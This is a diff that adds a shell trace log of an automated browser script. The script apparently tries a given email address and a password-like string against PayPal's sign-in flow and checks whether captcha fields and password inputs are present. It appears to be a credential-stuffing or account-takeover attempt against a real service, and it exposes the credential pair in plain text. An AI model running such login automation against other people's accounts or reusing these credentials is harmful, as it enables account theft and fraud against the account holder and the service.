@@ -1,0 +1,15 @@
++ python3 -m pip -q install playwright
++ python3 -m playwright install chromium
++ HL=0
++ xvfb-run -a python3 login31723b.py info@jewelenvy.ca A22THS64KHCU4VQF
+TRY info@jewelenvy.ca A22THS64KHCU4VQF
+SIGNIN_RETRY 0 400 15
+SIGNIN 200 True
+EMAILSTEP 200 27908
+CAPFIELDS [] hcap False
+RAWHEAD '{"cdnHostName":"www.paypalobjects.com","paypalDomain":"paypal.com","viewName":"contextualLoginView/signin","production":true,"isInlineUl":false,"isInjectedUl":false,"inlineUlSuffix":"","flowExecutionUrl":"/signin","device":"mobile","isMobile":true,"isWebKitBrowser":true,"coBrand":"us","signUpEndPoint":"/webapps/mpp/account-selection","pageName":{"page1":"pwd","page2":"pwd:::","pageError":"LoginWithUnconfirmedPhone"},"showLogo":{"type":"long"},"showFooter":{"type":"contentOnly"},"adsChallengeUrl"'
+NO_CAP_TEXT 
+PWD_INPUTS []
+RESULT False
++ echo DONE
+DONE
